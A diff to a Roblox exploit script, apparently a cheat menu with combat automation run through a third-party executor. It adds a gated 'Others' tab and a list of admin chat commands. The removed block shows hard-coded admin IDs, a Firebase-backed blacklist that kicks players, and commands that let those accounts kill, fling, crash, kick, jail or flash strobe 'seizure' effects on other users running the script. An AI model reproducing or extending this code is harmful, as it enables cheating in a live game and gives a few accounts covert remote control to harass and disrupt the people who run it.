@@ -548,60 +548,57 @@ local function AddTab(name, order, parentButton)
 	return page
 end
 
-local OthersUnlocked = IsAuthUser
-
-local function BuildOthersTab()
-	if OthersUnlocked then
-		return
-	end
-
-	OthersUnlocked = true
-	OthersPage = AddTab("Others", 7)
-	OthersTabInfo = Tabs["Others"]
-	SelectTab("Others")
-end
-
-local function RemoveOthersTab()
-	if not OthersUnlocked or IsAuthUser then
-		return
-	end
-
-	OthersUnlocked = false
-
-	local info = Tabs["Others"]
-
-	if info then
-		if info.button then info.button:Destroy() end
-		Tabs["Others"] = nil
-	end
-
-	local page = Pages["Others"]
-
-	if page then
-		page:Destroy()
-		Pages["Others"] = nil
-	end
-
-	OthersTabInfo = nil
-	OthersPage = MakePage()
-	warn("[vows] Others access expired")
-end
-
-_G.VOWS_BUILD_OTHERS = BuildOthersTab
-_G.VOWS_REMOVE_OTHERS = RemoveOthersTab
-
 local CombatPage = AddTab("Combat", 1)
 local KaPage = AddTab("Rage", 2)
 local WeavePage = AddTab("Weave", 3)
 local MiscPage = AddTab("Misc", 4)
 local VisualPage = MiscPage
 local ConfigsPage = AddTab("Configs", 6)
-local OthersPage = IsAuthUser and AddTab("Others", 7) or MakePage()
-local OthersTabInfo = Tabs["Others"]
-_G.VOWS_GET_OTHERS_PAGE = function() return OthersPage end
-_G.VOWS_HAS_OTHERS_TAB = function() return OthersTabInfo ~= nil end
+local OthersPage = AddTab("Others", 7)
+local OthersTabButton = Tabs.Others.button
+OthersTabButton.Visible = IsAuthUser
 local SettingsPage = AddTab("Settings", 99, SettingsTabButton)
 local FlingPage = MiscPage
+
+-- Others access: owners always have it, everyone else gets it from !goa for a set time
+Shared.OthersGrants = {}
+
+local function HasOthersAccess()
+	if IsAuthUser then
+		return true
+	end
+
+	local Exp = Shared.OthersGrants[LocalPlayer.UserId]
+
+	if not Exp then
+		return false
+	end
+
+	if Exp == -1 or os.time() < Exp then
+		return true
+	end
+
+	Shared.OthersGrants[LocalPlayer.UserId] = nil
+	return false
+end
+
+Shared.HasOthersAccess = HasOthersAccess
+
+function Shared.RefreshOthersAccess()
+	local Ok = HasOthersAccess()
+	OthersTabButton.Visible = Ok
+
+	if not Ok and Selected == "Others" then
+		SelectTab("Combat")
+	end
+end
+
+task.spawn(function()
+	while UIAlive do
+		pcall(Shared.RefreshOthersAccess)
+		task.wait(1)
+	end
+end)
 
 local Grip = New("TextButton", {
 	AnchorPoint = Vector2.new(1, 1),
@@ -618,10 +615,10 @@ local CURSOR_GAP = 2
 local CURSOR_THICK = 2
 
 local CursorGui = New("ScreenGui", {
-    Name = "LotusCursor",
-    ResetOnSpawn = false,
-    IgnoreGuiInset = true,
-    DisplayOrder = 60,
+	Name = "LotusCursor",
+	ResetOnSpawn = false,
+	IgnoreGuiInset = true,
+	DisplayOrder = 60,
 }, CoreGui)
 
 local Cursor = New("Frame", {
@@ -774,15 +771,15 @@ UserInputService.InputBegan:Connect(function(input, processed)
 end)
 
 RunService.RenderStepped:Connect(function()
-    local DDOpen = Shared.DDOpen == true
+	local DDOpen = Shared.DDOpen == true
 
-    Cursor.Visible = isOpen and not DDOpen
-    UserInputService.MouseIconEnabled = not isOpen or DDOpen
+	Cursor.Visible = isOpen and not DDOpen
+	UserInputService.MouseIconEnabled = not isOpen or DDOpen
 
-    if isOpen and not DDOpen then
-        local m = UserInputService:GetMouseLocation()
-        Cursor.Position = UDim2.fromOffset(m.X, m.Y)
-    end
+	if isOpen and not DDOpen then
+		local m = UserInputService:GetMouseLocation()
+		Cursor.Position = UDim2.fromOffset(m.X, m.Y)
+	end
 end)
 
 local function CreateToggle(Parent, Text, Default, Callback, Key, Locked)
@@ -2492,7 +2489,252 @@ RunSection(function()
 		Color3.fromRGB(0, 0, 0),
 	}, 0.25)
 
-	Label("Others", UDim2.new(1, 0, 0, 22), 0)
+	Label("Others", UDim2.new(1, 0, 0, 22), -1)
+
+	local PREFIX_DISPLAY = "!"
+
+	local COMMAND_LIST = {
+		{ "givecmd", "gc, cmdgiver, giveperms", "<player> [time]" },
+		{ "removecmd", "rc, takecmd, unadmin", "<player>" },
+		{ "giveothersaccess", "goa", "<player> [time]" },
+		{ "removeothersaccess", "ugoa, rgoa", "<player>" },
+		{ "blacklist", "bl, ban", "<player>" },
+		{ "unblacklist", "ubl", "<player>" },
+		{ "whitelist", "wl, unban", "<player>" },
+		{ "clearblacklist", "cbl", "" },
+		{ "whitelistall", "wla", "" },
+		{ "unblacklistall", "ubla", "" },
+		{ "cmdbar", "cb", "" },
+		{ "mobilebar", "mbar", "" },
+		{ "unload", "ul", "" },
+		{ "instanttp", "itp, igoto, goto, tp", "<player>" },
+		{ "resettp", "rtp, rgoto", "<player>" },
+		{ "view", "vw, spec, spectate", "<player>" },
+		{ "unview", "uvw, unspec, unspectate", "" },
+		{ "noclip", "nc", "" },
+		{ "clip", "cl", "" },
+		{ "fly", "fl", "[speed]" },
+		{ "unfly", "ufl", "" },
+		{ "orbit", "orb", "<player>" },
+		{ "unorbit", "uorb", "" },
+		{ "sbring", "sb, serverbring, sjoin", "<player>" },
+		{ "instantbring", "ibr, ibring", "<player>" },
+		{ "resetbring", "rbr, rbring, bring", "<player>" },
+		{ "freeze", "fr", "<player>" },
+		{ "unfreeze", "ufr", "<player>" },
+		{ "jail", "jl", "<player>" },
+		{ "unjail", "ujl", "<player>" },
+		{ "jumpcmd", "jc, jcmd", "<player>" },
+		{ "nojump", "nj", "<player>" },
+		{ "unnojump", "unj", "<player>" },
+		{ "invert", "rev, reverse", "<player>" },
+		{ "uninvert", "uinv, unrev", "<player>" },
+		{ "trip", "tr", "<player>" },
+		{ "untrip", "utr", "<player>" },
+		{ "float", "flt", "<player>" },
+		{ "unfloat", "uflt", "<player>" },
+		{ "lowgrav", "lg, moon", "" },
+		{ "invisible", "invis, iv", "<player>" },
+		{ "visible", "vis, v", "<player>" },
+		{ "headless", "hl", "<player>" },
+		{ "unheadless", "uhl", "<player>" },
+		{ "striptools", "st, notools", "<player>" },
+		{ "spin", "sp", "<player> [speed]" },
+		{ "unspin", "usp", "<player>" },
+		{ "fling", "flg", "<player>" },
+		{ "void", "vd", "<player>" },
+		{ "kill", "kl", "<player>" },
+		{ "loopkill", "lkl", "<player>" },
+		{ "unloopkill", "ulkl", "<player>" },
+		{ "follow", "fol, f", "<player>" },
+		{ "unfollow", "ufol, uf", "<player>" },
+		{ "piggyback", "pb, pbon, puton", "<player> [to <player>]" },
+		{ "unpiggyback", "upb, upbon", "<player>" },
+		{ "instantpiggyback", "ipb", "<player>" },
+		{ "resetpiggyback", "rpb, rpbon", "<player>" },
+		{ "blind", "bld", "<player>" },
+		{ "flashbang", "fb", "<player>" },
+		{ "unblind", "ubld, ufb", "<player>" },
+		{ "disco", "dsc", "" },
+		{ "undisco", "udsc", "" },
+		{ "seizure", "sz", "" },
+		{ "strobe", "str", "" },
+		{ "unseizure", "usz", "" },
+		{ "unstrobe", "ustr", "" },
+		{ "hideui", "hui", "" },
+		{ "showui", "sui", "" },
+		{ "mute", "mt", "" },
+		{ "firstperson", "fp, fps", "" },
+		{ "unfirstperson", "ufp, ufps", "" },
+		{ "horror", "hr", "" },
+		{ "unhorror", "uhr", "" },
+		{ "pinkify", "pk, pw, pinkworld", "" },
+		{ "unpinkify", "upk, upw, unpinkworld", "" },
+		{ "pinkscreen", "ps", "" },
+		{ "unpinkscreen", "ups", "" },
+		{ "pinkchar", "pc, barbie", "" },
+		{ "unpinkchar", "upc, unbarbie", "" },
+		{ "pinkneon", "pn", "" },
+		{ "unpinkneon", "upn", "" },
+		{ "rainbowchar", "rcr, rgb, rgbchar", "" },
+		{ "unrainbowchar", "urcr, urgb, unrgbchar", "" },
+		{ "clone", "cln", "" },
+		{ "unclone", "ucln", "" },
+		{ "matrix", "mtrx", "" },
+		{ "unmatrix", "umtrx", "" },
+		{ "earthquake", "eq, sh, shake", "[intensity]" },
+		{ "unearthquake", "ueq, ush, unshake", "" },
+		{ "crash", "cr", "" },
+		{ "kick", "none", "<player> [reason]" },
+		{ "day / night / sunset", "none", "" },
+	}
+
+	local CmdPopup = New("CanvasGroup", {
+		AnchorPoint = Vector2.new(0.5, 0.5),
+		Position = UDim2.new(0.5, 0, 0.5, 0),
+		Size = UDim2.fromOffset(340, 420),
+		BackgroundColor3 = PANEL,
+		BackgroundTransparency = 0.02,
+		BorderSizePixel = 0,
+		GroupTransparency = 1,
+		Visible = false,
+		ZIndex = 50,
+	}, DD_GUI)
+	Corner(CmdPopup, 14)
+	Stroke(CmdPopup, WHITE, 1, 0.35)
+
+	New("TextLabel", {
+		Size = UDim2.new(1, -60, 0, 30),
+		Position = UDim2.fromOffset(14, 8),
+		BackgroundTransparency = 1,
+		Text = "Command List",
+		TextColor3 = WHITE,
+		Font = Enum.Font.GothamBold,
+		TextSize = 14,
+		TextXAlignment = Enum.TextXAlignment.Left,
+		ZIndex = 51,
+	}, CmdPopup)
+
+	local CmdClose = New("TextButton", {
+		AnchorPoint = Vector2.new(1, 0),
+		Size = UDim2.fromOffset(26, 26),
+		Position = UDim2.new(1, -10, 0, 10),
+		BackgroundColor3 = CONTROL,
+		BackgroundTransparency = 0.3,
+		Text = "X",
+		TextColor3 = GREY,
+		Font = Enum.Font.GothamBold,
+		TextSize = 12,
+		AutoButtonColor = false,
+		BorderSizePixel = 0,
+		ZIndex = 51,
+	}, CmdPopup)
+	Corner(CmdClose, 7)
+
+	New("Frame", {
+		Size = UDim2.new(1, -20, 0, 1),
+		Position = UDim2.fromOffset(10, 44),
+		BackgroundColor3 = WHITE,
+		BackgroundTransparency = 0.7,
+		BorderSizePixel = 0,
+		ZIndex = 51,
+	}, CmdPopup)
+
+	local CmdScroll = New("ScrollingFrame", {
+		Position = UDim2.fromOffset(10, 52),
+		Size = UDim2.new(1, -20, 1, -62),
+		BackgroundTransparency = 1,
+		BorderSizePixel = 0,
+		ScrollBarThickness = 3,
+		ScrollBarImageColor3 = GREY,
+		CanvasSize = UDim2.new(0, 0, 0, 0),
+		AutomaticCanvasSize = Enum.AutomaticSize.Y,
+		ZIndex = 51,
+	}, CmdPopup)
+
+	New("UIListLayout", { Padding = UDim.new(0, 4), SortOrder = Enum.SortOrder.LayoutOrder }, CmdScroll)
+
+	for i, c in ipairs(COMMAND_LIST) do
+		local Row = New("Frame", {
+			Size = UDim2.new(1, -8, 0, 38),
+			BackgroundColor3 = ROW_BG,
+			BackgroundTransparency = ROW_TRANSP,
+			BorderSizePixel = 0,
+			LayoutOrder = i,
+			ZIndex = 51,
+		}, CmdScroll)
+		Corner(Row, 7)
+
+		New("TextLabel", {
+			Size = UDim2.new(1, -12, 0, 18),
+			Position = UDim2.fromOffset(8, 3),
+			BackgroundTransparency = 1,
+			Text = PREFIX_DISPLAY .. c[1] .. (c[3] ~= "" and ("  " .. c[3]) or ""),
+			TextColor3 = WHITE,
+			Font = Enum.Font.GothamBold,
+			TextSize = 12,
+			TextXAlignment = Enum.TextXAlignment.Left,
+			TextTruncate = Enum.TextTruncate.AtEnd,
+			ZIndex = 52,
+		}, Row)
+
+		New("TextLabel", {
+			Size = UDim2.new(1, -12, 0, 14),
+			Position = UDim2.fromOffset(8, 21),
+			BackgroundTransparency = 1,
+			Text = "aliases: " .. c[2],
+			TextColor3 = DIM,
+			Font = Enum.Font.Gotham,
+			TextSize = 10,
+			TextXAlignment = Enum.TextXAlignment.Left,
+			TextTruncate = Enum.TextTruncate.AtEnd,
+			ZIndex = 52,
+		}, Row)
+	end
+
+	local CmdOpen = false
+
+	local function SetCmdPopup(State)
+		CmdOpen = State
+		Shared.DDOpen = State
+
+		if State then
+			CmdPopup.Visible = true
+		end
+
+		TweenService:Create(CmdPopup, TweenInfo.new(0.2, Enum.EasingStyle.Quint), {
+			GroupTransparency = State and 0 or 1,
+		}):Play()
+
+		if not State then
+			task.delay(0.22, function()
+				if not CmdOpen then
+					CmdPopup.Visible = false
+				end
+			end)
+		end
+	end
+
+	local CmdListButton = New("TextButton", {
+		Size = UDim2.new(1, -2, 0, 36),
+		BackgroundColor3 = CONTROL,
+		Text = "Command List",
+		TextColor3 = WHITE,
+		Font = Enum.Font.GothamMedium,
+		TextSize = 12,
+		AutoButtonColor = false,
+		BorderSizePixel = 0,
+		LayoutOrder = 0,
+	}, OthersPage)
+	Corner(CmdListButton, 8)
+
+	CmdListButton.MouseButton1Click:Connect(function()
+		SetCmdPopup(not CmdOpen)
+	end)
+
+	CmdClose.MouseButton1Click:Connect(function()
+		SetCmdPopup(false)
+	end)
 
 	local SelectToggle = CreateToggle(OthersPage, "Select Player", false, function(State)
 		SelectOn = State
@@ -2934,7 +3176,7 @@ RunSection(function()
 	end)
 
 	Conn(UserInputService.InputBegan:Connect(function(input, processed)
-		if processed or not SelectOn or not IsPress(input) then
+		if processed or not SelectOn or not IsPress(input) or not HasOthersAccess() then
 			return
 		end
 
@@ -3571,7 +3813,7 @@ RunSection(function()
 		end
 	end
 
-local PATTERNS = {
+	local PATTERNS = {
 		{ Id = "flip24", Kind = "flip", P = 0.24 },
 		{ Id = "flip27", Kind = "flip", P = 0.27 },
 		{ Id = "flip30", Kind = "flip", P = 0.30 },
@@ -6744,19 +6986,19 @@ RunSection(function()
 	end, "AutoM1")
 	AutoM1Toggle.LayoutOrder = 20
 
-MakeDropdown(AutoM1Toggle, CombatPage, 21, {
-	{ Text = "Always", Value = "Always" },
-	{ Text = "Hold", Value = "Hold" },
-	{ Text = "Toggle", Value = "Toggle" },
-}, function()
-	return M1Mode
-end, function(Value)
-	M1Mode = Value
-	Config.AutoM1Mode = Value
-	SaveConfig()
+	MakeDropdown(AutoM1Toggle, CombatPage, 21, {
+		{ Text = "Always", Value = "Always" },
+		{ Text = "Hold", Value = "Hold" },
+		{ Text = "Toggle", Value = "Toggle" },
+	}, function()
+		return M1Mode
+	end, function(Value)
+		M1Mode = Value
+		Config.AutoM1Mode = Value
+		SaveConfig()
+		UpdateModeText()
+	end)
 	UpdateModeText()
-end)
-UpdateModeText()
 
 	local M1CooldownSlider = CreateSlider(CombatPage, "M1 Cooldown", 0, 1, 0.01, 0, function(Value)
 		M1Cooldown = Value
@@ -8010,41 +8252,41 @@ RunSection(function()
 	end, "AutoKa")
 	KaToggle.LayoutOrder = 10
 
-local function SetPrefireText()
-	for _, Child in ipairs(KaToggle:GetChildren()) do
-		if Child:IsA("TextLabel") then
-			Child.Text = "Prediction Ka - " .. KaPrefire
-			break
+	local function SetPrefireText()
+		for _, Child in ipairs(KaToggle:GetChildren()) do
+			if Child:IsA("TextLabel") then
+				Child.Text = "Prediction Ka - " .. KaPrefire
+				break
+			end
 		end
 	end
-end
 
-MakeDropdown(KaToggle, KaPage, 11, {
-	{ Text = "Weave", Value = "Weave" },
-	{ Text = "Attack", Value = "Attack" },
-	{
-		Text = "Both",
-		Toggle = true,
-		Visible = function()
-			return KaPrefire == "Attack"
-		end,
-		Get = function()
-			return Config.KaBoth == true
-		end,
-		Set = function(Value)
-			Config.KaBoth = Value
-			SaveConfig()
-		end,
-	},
-}, function()
-	return KaPrefire
-end, function(Value)
-	KaPrefire = Value
-	Config.KaPrefire = Value
-	SaveConfig()
+	MakeDropdown(KaToggle, KaPage, 11, {
+		{ Text = "Weave", Value = "Weave" },
+		{ Text = "Attack", Value = "Attack" },
+		{
+			Text = "Both",
+			Toggle = true,
+			Visible = function()
+				return KaPrefire == "Attack"
+			end,
+			Get = function()
+				return Config.KaBoth == true
+			end,
+			Set = function(Value)
+				Config.KaBoth = Value
+				SaveConfig()
+			end,
+		},
+	}, function()
+		return KaPrefire
+	end, function(Value)
+		KaPrefire = Value
+		Config.KaPrefire = Value
+		SaveConfig()
+		SetPrefireText()
+	end)
 	SetPrefireText()
-end)
-SetPrefireText()
 
 	local KaOpenToggle = CreateToggle(KaPage, "Openings Only", true, function(State)
 		KaOpenOnly = State
@@ -9873,2255 +10115,2201 @@ Main.Visible = false
 task.defer(Open)
 
 task.spawn(function()
-    local OWNER_ID = 12007715077
-
-    local BASE_ADMIN_IDS = {
-        [12007715077] = true,
-        [10854303549] = true,
-        [10456406006] = true,
-        [12013878584] = true,
-        [12115389962] = true,
-        [11704902943] = true,
-    }
-
-    local PREFIX = "!"
-    local DATABASE_URL = "https://lala-3de7c-default-rtdb.firebaseio.com"
-
-    local PlayersService = game:GetService("Players")
-    local RunService = game:GetService("RunService")
-    local HttpService = game:GetService("HttpService")
-    local UserInputService = game:GetService("UserInputService")
-    local ContextActionService = game:GetService("ContextActionService")
-    local TeleportService = game:GetService("TeleportService")
-    local CoreGui = game:GetService("CoreGui")
-    local Lighting = game:GetService("Lighting")
-    local SoundService = game:GetService("SoundService")
-    local StarterGui = game:GetService("StarterGui")
-    local TextChatService = game:GetService("TextChatService")
-
-    local LocalClient = PlayersService.LocalPlayer
-    while not LocalClient do
-        PlayersService.PlayerAdded:Wait()
-        LocalClient = PlayersService.LocalPlayer
-    end
-
-    local Base = string.gsub(DATABASE_URL, "/+$", "")
-    local Http = request or http_request or (syn and syn.request) or (http and http.request)
-
-    local tempAdminGrants = {}
-    local tempOthersAccess = {}
-    local activeOrbitConnection = nil
-    local activeNoclipConnection = nil
-    local activeJailLoop = nil
-    local activeHorrorLoop = nil
-    local activePiggybackConnection = nil
-    local activeFollowConnection = nil
-    local activeFloatPart = nil
-    local activeFloatConnection = nil
-    local activeFlyConnection = nil
-    local activeFlyBV = nil
-    local activeFlyBG = nil
-    local activeSeizureConnection = nil
-    local activeDiscoConnection = nil
-    local activeRainbowCharConnection = nil
-    local activeTripConnection = nil
-    local activeNoJumpConnection = nil
-    local activeCloneModel = nil
-    local activeMatrixGui = nil
-    local activeMatrixConnection = nil
-    local activeShakeConnection = nil
-    local originalBackpackItems = {}
-    local savedCharColors = {}
-    local savedWorldParts = {}
-
-    local function hasOthersAccess(userId)
-        local idNum = tonumber(userId)
-        if not idNum then return false end
-        if OWNER_ID == idNum or BASE_ADMIN_IDS[idNum] then return true end
-        local exp = tempOthersAccess[idNum]
-        if exp then
-            if exp == -1 or os.time() < exp then
-                return true
-            else
-                tempOthersAccess[idNum] = nil
-            end
-        end
-        return false
-    end
-
-    local function isUserAdmin(userId)
-        local idNum = tonumber(userId)
-        if not idNum then return false end
-        if BASE_ADMIN_IDS[idNum] then return true end
-        local exp = tempAdminGrants[idNum]
-        if exp then
-            if exp == -1 or os.time() < exp then
-                return true
-            else
-                tempAdminGrants[idNum] = nil
-            end
-        end
-        return false
-    end
-
-    local function FirebaseCall(method, path, body)
-        if Base == "" or not Http then return nil end
-        local ok, res = pcall(Http, {
-            Url = Base .. path .. ".json",
-            Method = method,
-            Headers = { ["Content-Type"] = "application/json" },
-            Body = body and HttpService:JSONEncode(body) or nil,
-        })
-        if ok and type(res) == "table" and type(res.StatusCode) == "number" and res.StatusCode >= 200 and res.StatusCode < 300 then
-            return res.Body or ""
-        end
-        return nil
-    end
-
-    local BLACKLIST_FILE = "IsaevaBlacklist.json"
-    local Blacklist = {}
-
-    local function SaveBlacklist()
-        pcall(function()
-            if type(writefile) == "function" then
-                writefile(BLACKLIST_FILE, HttpService:JSONEncode(Blacklist))
-            end
-        end)
-    end
-
-    local function ClearAllBlacklist()
-        Blacklist = {}
-        SaveBlacklist()
-        pcall(function()
-            FirebaseCall("DELETE", "/blacklist", nil)
-        end)
-    end
-
-    pcall(function()
-        if type(isfile) == "function" and type(readfile) == "function" and isfile(BLACKLIST_FILE) then
-            local decoded = HttpService:JSONDecode(readfile(BLACKLIST_FILE))
-            if type(decoded) == "table" then Blacklist = decoded end
-        end
-    end)
-
-    ClearAllBlacklist()
-
-    local function CheckBlacklist(player)
-        if not player or isUserAdmin(player.UserId) then return end
-        local data = Blacklist[tostring(player.UserId)]
-        if data then
-            local adminName = data.admin or "Admin"
-            player:Kick("\nBlacklisted\nBy " .. adminName .. " /isaveil to appeal")
-        end
-    end
-
-    PlayersService.PlayerAdded:Connect(CheckBlacklist)
-    for _, plr in ipairs(PlayersService:GetPlayers()) do
-        CheckBlacklist(plr)
-    end
-
-    local function sanitizeText(str)
-        if type(str) ~= "string" then return "" end
-        str = string.gsub(str, "<[^>]+>", "")
-        str = string.match(str, "^%s*(.-)%s*$") or ""
-        return str
-    end
-
-    local function matchesQuery(playerObj, query)
-        if not playerObj or not query or query == "" then return false end
-        local lowerQuery = string.lower(query)
-        if tostring(playerObj.UserId) == query then return true end
-
-        local currentName = string.lower(playerObj.Name)
-        local currentDisplay = string.lower(playerObj.DisplayName)
-
-        if currentName == lowerQuery or currentDisplay == lowerQuery then return true end
-        if string.find(currentName, lowerQuery, 1, true) ~= nil then return true end
-        if string.find(currentDisplay, lowerQuery, 1, true) ~= nil then return true end
-        return false
-    end
-
-    local function isTargeted(playerObj, senderIdNum, targetNameQuery)
-        if not playerObj or not targetNameQuery or targetNameQuery == "" then return false end
-        local lowerTarget = string.lower(targetNameQuery)
-        if lowerTarget == "all" or lowerTarget == "everyone" then
-            return true
-        end
-        if lowerTarget == "others" then
-            return playerObj.UserId ~= senderIdNum
-        end
-        if lowerTarget == "me" then
-            return playerObj.UserId == senderIdNum
-        end
-        return matchesQuery(playerObj, targetNameQuery)
-    end
-
-    local function findFirstPlayer(query)
-        if not query or query == "" then return nil end
-        local lowerQuery = string.lower(query)
-        if lowerQuery == "me" then return LocalClient end
-
-        for _, plr in ipairs(PlayersService:GetPlayers()) do
-            if tostring(plr.UserId) == query or string.lower(plr.Name) == lowerQuery or string.lower(plr.DisplayName) == lowerQuery then
-                return plr
-            end
-        end
-        for _, plr in ipairs(PlayersService:GetPlayers()) do
-            if matchesQuery(plr, query) then
-                return plr
-            end
-        end
-        return nil
-    end
-
-    local function resolveUserId(query)
-        if not query or query == "" then return nil, nil end
-        local cleanQuery = string.match(tostring(query), "^%s*(.-)%s*$") or ""
-        if cleanQuery == "" then return nil, nil end
-
-        local numericId = tonumber(cleanQuery)
-        if numericId then
-            local inServer = PlayersService:GetPlayerByUserId(numericId)
-            if inServer then return numericId, inServer.Name end
-            local ok, name = pcall(function() return PlayersService:GetNameFromUserIdAsync(numericId) end)
-            return numericId, (ok and name or tostring(numericId))
-        end
-
-        local inServer = findFirstPlayer(cleanQuery)
-        if inServer then return inServer.UserId, inServer.Name end
-
-        local ok, fetchedId = pcall(function() return PlayersService:GetUserIdFromNameAsync(cleanQuery) end)
-        if ok and fetchedId then return tonumber(fetchedId), cleanQuery end
-        return nil, nil
-    end
-
-    local function removeFromBlacklistByQuery(rawQuery)
-        local q = string.match(tostring(rawQuery or ""), "^%s*(.-)%s*$") or ""
-        local lowerQ = string.lower(q)
-
-        if lowerQ == "all" or lowerQ == "everyone" or lowerQ == "*" then
-            ClearAllBlacklist()
-            return
-        end
-
-        pcall(function()
-            if type(isfile) == "function" and type(readfile) == "function" and isfile(BLACKLIST_FILE) then
-                local decoded = HttpService:JSONDecode(readfile(BLACKLIST_FILE))
-                if type(decoded) == "table" then Blacklist = decoded end
-            end
-        end)
-
-        local removedAny = false
-        local resolvedId = resolveUserId(q)
-        if resolvedId then
-            local idKey = tostring(resolvedId)
-            if Blacklist[idKey] ~= nil then
-                Blacklist[idKey] = nil
-                removedAny = true
-            end
-            pcall(function() FirebaseCall("DELETE", "/blacklist/" .. idKey, nil) end)
-        end
-
-        local numOnly = string.match(q, "^@?(%d+)$")
-        if numOnly and Blacklist[numOnly] ~= nil then
-            Blacklist[numOnly] = nil
-            removedAny = true
-            pcall(function() FirebaseCall("DELETE", "/blacklist/" .. numOnly, nil) end)
-        end
-
-        for idStr, info in pairs(Blacklist) do
-            local keyMatch = (string.lower(tostring(idStr)) == lowerQ)
-            local nameMatch = false
-            local displayMatch = false
-            if type(info) == "table" then
-                if info.name and string.find(string.lower(tostring(info.name)), lowerQ, 1, true) then
-                    nameMatch = true
-                end
-                if info.displayName and string.find(string.lower(tostring(info.displayName)), lowerQ, 1, true) then
-                    displayMatch = true
-                end
-            elseif type(info) == "string" then
-                if string.find(string.lower(info), lowerQ, 1, true) then
-                    nameMatch = true
-                end
-            end
-
-            if keyMatch or nameMatch or displayMatch then
-                Blacklist[idStr] = nil
-                removedAny = true
-                pcall(function() FirebaseCall("DELETE", "/blacklist/" .. tostring(idStr), nil) end)
-            end
-        end
-
-        if removedAny then
-            SaveBlacklist()
-        end
-    end
-
-    local function instantTeleport(charToMove, targetCFrame)
-        if not charToMove or not targetCFrame then return end
-        local root = charToMove:FindFirstChild("HumanoidRootPart")
-        local hum = charToMove:FindFirstChildOfClass("Humanoid")
-        if not root then return end
-
-        if hum then
-            hum.Sit = false
-            hum:ChangeState(Enum.HumanoidStateType.GettingUp)
-        end
-
-        root.AssemblyLinearVelocity = Vector3.zero
-        root.AssemblyAngularVelocity = Vector3.zero
-        charToMove:PivotTo(targetCFrame)
-        root.CFrame = targetCFrame
-    end
-
-    local function resetTeleport(charToMove, targetCFrame)
-        if not charToMove or not targetCFrame then return end
-        task.spawn(function()
-            local myHum = charToMove:FindFirstChildOfClass("Humanoid")
-            if myHum then myHum.Health = 0 end
-
-            local newChar = LocalClient.CharacterAdded:Wait()
-            local root = newChar:WaitForChild("HumanoidRootPart", 5)
-            local timeout = 0
-            while (not root or not root.Parent) and timeout < 25 do
-                task.wait(0.1)
-                timeout = timeout + 1
-                root = newChar:FindFirstChild("HumanoidRootPart")
-            end
-
-            if newChar and root then
-                for _ = 1, 6 do
-                    if root and root.Parent then
-                        root.AssemblyLinearVelocity = Vector3.zero
-                        root.AssemblyAngularVelocity = Vector3.zero
-                        newChar:PivotTo(targetCFrame)
-                        root.CFrame = targetCFrame
-                    end
-                    RunService.Heartbeat:Wait()
-                end
-            end
-        end)
-    end
-
-    local function getAnchorRoot(anchorQuery, senderIdNum)
-        local q = tostring(anchorQuery or "")
-        local lowerQ = string.lower(q)
-        if q == "" or lowerQ == "me" or lowerQ == "sender" then
-            local senderPlr = PlayersService:GetPlayerByUserId(senderIdNum)
-            return senderPlr and senderPlr.Character and senderPlr.Character:FindFirstChild("HumanoidRootPart"), senderPlr
-        end
-        local anchorPlr = findFirstPlayer(q)
-        return anchorPlr and anchorPlr.Character and anchorPlr.Character:FindFirstChild("HumanoidRootPart"), anchorPlr
-    end
-
-    local function joinTargetServer(targetQuery, senderIdNum)
-        local placeId = game.PlaceId
-        local jobId = game.JobId
-        if not placeId or placeId == 0 then return end
-
-        local targetId = nil
-        if targetQuery and targetQuery ~= "" then
-            targetId = resolveUserId(targetQuery)
-        elseif senderIdNum then
-            targetId = tonumber(senderIdNum)
-        end
-
-        if targetId and targetId ~= LocalClient.UserId then
-            local currentServerPlr = PlayersService:GetPlayerByUserId(targetId)
-            if currentServerPlr and jobId and jobId ~= "" then
-                pcall(function()
-                    TeleportService:TeleportToPlaceInstance(placeId, jobId, LocalClient)
-                end)
-                return
-            end
-
-            local okOnline, _, _, foundJobId, foundPlaceId = pcall(function()
-                return TeleportService:GetPlayerPlaceInstanceAsync(targetId)
-            end)
-            if okOnline and foundJobId and foundJobId ~= "" then
-                local destPlace = tonumber(foundPlaceId) or placeId
-                pcall(function()
-                    TeleportService:TeleportToPlaceInstance(destPlace, foundJobId, LocalClient)
-                end)
-                return
-            end
-        end
-
-        if jobId and jobId ~= "" then
-            pcall(function()
-                TeleportService:TeleportToPlaceInstance(placeId, jobId, LocalClient)
-            end)
-        end
-    end
-
-    local function getGuiContainers()
-        local containers = {}
-        local seen = {}
-        local function addContainer(c)
-            if c and not seen[c] then
-                seen[c] = true
-                table.insert(containers, c)
-            end
-        end
-        pcall(function()
-            if type(gethui) == "function" then
-                addContainer(gethui())
-            end
-        end)
-        pcall(function()
-            local _ = CoreGui.Name
-            addContainer(CoreGui)
-        end)
-        local pg = LocalClient:FindFirstChild("PlayerGui") or LocalClient:WaitForChild("PlayerGui", 5)
-        addContainer(pg)
-        return containers
-    end
-
-    local function getPrimaryGuiContainer()
-        local target = nil
-        pcall(function()
-            if type(gethui) == "function" then
-                target = gethui()
-            end
-        end)
-        if not target then
-            pcall(function()
-                local _ = CoreGui.Name
-                target = CoreGui
-            end)
-        end
-        if not target then
-            target = LocalClient:FindFirstChild("PlayerGui") or LocalClient:WaitForChild("PlayerGui", 5)
-        end
-        return target
-    end
-
-    local function clearHorror()
-        if activeHorrorLoop then
-            activeHorrorLoop:Disconnect()
-            activeHorrorLoop = nil
-        end
-
-        local cam = workspace.CurrentCamera
-        if cam then cam.FieldOfView = 70 end
-
-        Lighting.ClockTime = 14
-        Lighting.Brightness = 2
-        Lighting.Ambient = Color3.fromRGB(127, 127, 127)
-        Lighting.OutdoorAmbient = Color3.fromRGB(127, 127, 127)
-        Lighting.FogStart = 0
-        Lighting.FogEnd = 100000
-
-        pcall(function()
-            if Lighting:FindFirstChild("IsaevaHorrorCC") then Lighting.IsaevaHorrorCC:Destroy() end
-            if Lighting:FindFirstChild("IsaevaHorrorAtmos") then Lighting.IsaevaHorrorAtmos:Destroy() end
-        end)
-
-        for _, oldSnd in ipairs(SoundService:GetChildren()) do
-            if string.sub(oldSnd.Name, 1, 12) == "IsaevaHorror" then oldSnd:Destroy() end
-        end
-
-        pcall(function()
-            StarterGui:SetCoreGuiEnabled(Enum.CoreGuiType.Chat, true)
-            StarterGui:SetCoreGuiEnabled(Enum.CoreGuiType.PlayerList, true)
-            StarterGui:SetCoreGuiEnabled(Enum.CoreGuiType.Backpack, true)
-        end)
-
-        local backpack = LocalClient:FindFirstChildOfClass("Backpack")
-        if backpack and #originalBackpackItems > 0 then
-            for _, item in ipairs(originalBackpackItems) do
-                if item then item:Clone().Parent = backpack end
-            end
-            originalBackpackItems = {}
-        end
-
-        for _, parentObj in ipairs(getGuiContainers()) do
-            local hg = parentObj:FindFirstChild("IsaevaHorrorGui")
